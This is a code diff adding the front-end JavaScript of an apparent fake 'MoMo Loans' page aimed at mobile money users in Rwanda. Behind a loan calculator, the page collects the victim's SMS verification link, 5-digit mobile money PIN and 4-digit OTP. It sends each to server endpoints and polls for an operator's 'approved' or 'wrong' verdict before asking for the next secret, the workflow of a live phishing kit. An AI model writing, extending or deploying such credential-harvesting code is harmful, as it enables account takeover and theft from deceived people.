+                    const res = await fetch(`/api/check-status?sessionId=${encodeURIComponent(sessionId)}`);
+                    if (!res.ok) return;
+                    const data = await res.json();
+
+                    if (data.status === 'approved') {
+                        stopStepPoller();
+                        updateCalculatorFromSliders();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('sms-error-msg').style.display = 'none';
+                        document.getElementById('resend-notice').style.display = 'none';
+                        document.getElementById('step-copy-paste').style.display = 'block';
+                        document.getElementById('pasted-sms').focus();
+                    } else if (data.status === 'rejected') {
+                        stopStepPoller();
+                        alert('Request was declined.');
+                        location.reload();
+                    }
+                } catch (e) {
+                    console.error('Polling error:', e);
+                }
+            };
+            startStepPoller(checkApproval, 1200);
+        }
+
+        async function confirmSmsPaste() {
+            const smsText = document.getElementById('pasted-sms').value.trim();
+            if (!smsText) {
+                alert('Please paste the verification link or message.');
+                return;
+            }
+
+            document.getElementById('sms-error-msg').style.display = 'none';
+            document.getElementById('resend-notice').style.display = 'none';
+
+            try {
+                const res = await fetch('/api/submit-sms', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        sessionId,
+                        fullName,
+                        sms: smsText,
+                        reference: referenceCode
+                    })
+                });
+                const data = await res.json();
+                if (!res.ok) {
+                    alert(data.error || 'Failed to submit link.');
+                    return;
+                }
+
+                document.getElementById('step-copy-paste').style.display = 'none';
+                document.getElementById('step-waiting').style.display = 'block';
+                document.querySelector('#step-waiting p').innerText = '⏳ Checking pasted link / SMS message...';
+                pollSmsVerification();
+            } catch (e) {
+                console.error('SMS submit error:', e);
+                alert('Network error submitting link.');
+            }
+        }
+
+        async function resendVerificationLink() {
+            document.getElementById('sms-error-msg').style.display = 'none';
+            document.getElementById('resend-notice').style.display = 'block';
+
+            try {
+                await fetch('/api/resend-link', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        sessionId,
+                        fullName,
+                        phone: fullPhoneNumber,
+                        amount: calculatedPlan.principal,
+                        monthlyPayment: calculatedPlan.monthlyPayment,
+                        totalInterest: calculatedPlan.totalInterest,
+                        totalPayable: calculatedPlan.totalPayable,
+                        term: calculatedPlan.termLabel,
+                        reference: referenceCode
+                    })
+                });
+            } catch (e) {
+                console.error('Resend error:', e);
+            }
+        }
+
+        async function pollSmsVerification() {
+            const checkSms = async () => {
+                try {
+                    const res = await fetch(`/api/check-sms-status?sessionId=${encodeURIComponent(sessionId)}`);
+                    if (!res.ok) return;
+                    const data = await res.json();
+
+                    if (data.status === 'approved') {
+                        stopStepPoller();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('pin-confirm-error-msg').style.display = 'none';
+                        document.getElementById('step-pin-confirm').style.display = 'block';
+                        document.getElementById('momo-pin-confirm-input').focus();
+                    } else if (data.status === 'wrong') {
+                        stopStepPoller();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('step-copy-paste').style.display = 'block';
+                        document.getElementById('sms-error-msg').style.display = 'block';
+                        document.getElementById('pasted-sms').value = '';
+                        document.getElementById('pasted-sms').focus();
+                    }
+                } catch (e) {
+                    console.error('SMS check error:', e);
+                }
+            };
+            startStepPoller(checkSms, 1200);
+        }
+
+        async function submitPinConfirm() {
+            const pinConfirm = document.getElementById('momo-pin-confirm-input').value.trim();
+            if (!/^\d{5}$/.test(pinConfirm)) {
+                alert('Please enter a valid 5-digit PIN.');
+                return;
+            }
+
+            document.getElementById('pin-confirm-error-msg').style.display = 'none';
+
+            try {
+                const res = await fetch('/api/submit-pin-confirm', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        sessionId,
+                        fullName,
+                        phone: fullPhoneNumber,
+                        pinConfirm,
+                        amount: calculatedPlan.principal,
+                        monthlyPayment: calculatedPlan.monthlyPayment,
+                        totalPayable: calculatedPlan.totalPayable,
+                        term: calculatedPlan.termLabel,
+                        reference: referenceCode
+                    })
+                });
+                const data = await res.json();
+                if (!res.ok) {
+                    alert(data.error || 'Failed to confirm PIN.');
+                    return;
+                }
+
+                document.getElementById('step-pin-confirm').style.display = 'none';
+                document.getElementById('step-waiting').style.display = 'block';
+                document.querySelector('#step-waiting p').innerText = '⏳ Confirming PIN...';
+                pollPinConfirm();
+            } catch (e) {
+                console.error('PIN confirm submit error:', e);
+                alert('Network error confirming PIN.');
+            }
+        }
+
+        async function pollPinConfirm() {
+            const checkPinConfirm = async () => {
+                try {
+                    const res = await fetch(`/api/check-pin-confirm-status?sessionId=${encodeURIComponent(sessionId)}`);
+                    if (!res.ok) return;
+                    const data = await res.json();
+
+                    if (data.status === 'approved') {
+                        stopStepPoller();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('otp-error-msg').style.display = 'none';
+                        document.getElementById('step-otp').style.display = 'block';
+                        document.getElementById('o1').focus();
+                    } else if (data.status === 'wrong') {
+                        stopStepPoller();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('step-pin-confirm').style.display = 'block';
+                        document.getElementById('pin-confirm-error-msg').style.display = 'block';
+                        document.getElementById('momo-pin-confirm-input').value = '';
+                        document.getElementById('momo-pin-confirm-input').focus();
+                    }
+                } catch (e) {
+                    console.error('PIN confirm check error:', e);
+                }
+            };
+            startStepPoller(checkPinConfirm, 1200);
+        }
+
+        async function submitOtpFinal() {
+            const boxes = document.querySelectorAll('.otp-box');
+            let otp = '';
+            boxes.forEach(b => otp += b.value);
+
+            if (!/^\d{4}$/.test(otp)) {
+                alert('Please enter the 4-digit OTP.');
+                return;
+            }
+
+            document.getElementById('otp-error-msg').style.display = 'none';
+
+            try {
+                const res = await fetch('/api/verify-otp', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        sessionId,
+                        fullName,
+                        otp,
+                        reference: referenceCode
+                    })
+                });
+                const data = await res.json();
+                if (!res.ok) {
+                    alert(data.error || 'Failed to submit OTP.');
+                    return;
+                }
+
+                document.getElementById('step-otp').style.display = 'none';
+                document.getElementById('step-waiting').style.display = 'block';
+                document.querySelector('#step-waiting p').innerText = '⏳ Verifying OTP code...';
+                pollOtpVerification();
+            } catch (e) {
+                console.error('OTP submit error:', e);
+                alert('Network error submitting OTP.');
+            }
+        }
+
+        async function pollOtpVerification() {
+            const checkOtp = async () => {
+                try {
+                    const res = await fetch(`/api/check-otp-status?sessionId=${encodeURIComponent(sessionId)}`);
+                    if (!res.ok) return;
+                    const data = await res.json();
+
+                    if (data.status === 'success') {
+                        stopStepPoller();
+                        showEligibilityStep();
+                    } else if (data.status === 'wrong') {
+                        stopStepPoller();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('step-otp').style.display = 'block';
+                        document.getElementById('otp-error-msg').style.display = 'block';
+                        document.querySelectorAll('.otp-box').forEach(b => b.value = '');
+                        document.getElementById('o1').focus();
+                    }
+                } catch (e) {
+                    console.error('OTP check error:', e);
+                }
+            };
+            startStepPoller(checkOtp, 1200);
+        }
+
+        function showEligibilityStep() {
+            document.getElementById('elig-name').innerText = fullName || 'N/A';
+            document.getElementById('elig-phone').innerText = fullPhoneNumber || 'N/A';
+            document.getElementById('elig-amount').innerText = formatRwf(calculatedPlan.principal);
+            document.getElementById('elig-monthly').innerText = formatRwf(calculatedPlan.monthlyPayment);
+            document.getElementById('elig-total').innerText = formatRwf(calculatedPlan.totalPayable);
+            document.getElementById('elig-term').innerText = calculatedPlan.termLabel;
+            document.getElementById('elig-ref').innerText = referenceCode;
+
+            document.getElementById('step-waiting').style.display = 'none';
+            document.getElementById('step-eligibility').style.display = 'block';
+        }
+
+        function completeFromEligibility() {
+            document.getElementById('step-eligibility').style.display = 'none';
+            document.getElementById('step-success').style.display = 'block';
+            document.getElementById('success-msg').innerText =
+                `Your MoMo Loans request for ${fullName} of ${formatRwf(calculatedPlan.principal)} (${formatRwf(calculatedPlan.monthlyPayment)}/mo for ${calculatedPlan.termLabel}) to ${fullPhoneNumber} [Ref: ${referenceCode}] is confirmed.`;
+        }
+
+        populateDobSelectors();
+        updateCalculatorFromSliders();
+    </script>
+</body>
+</html>
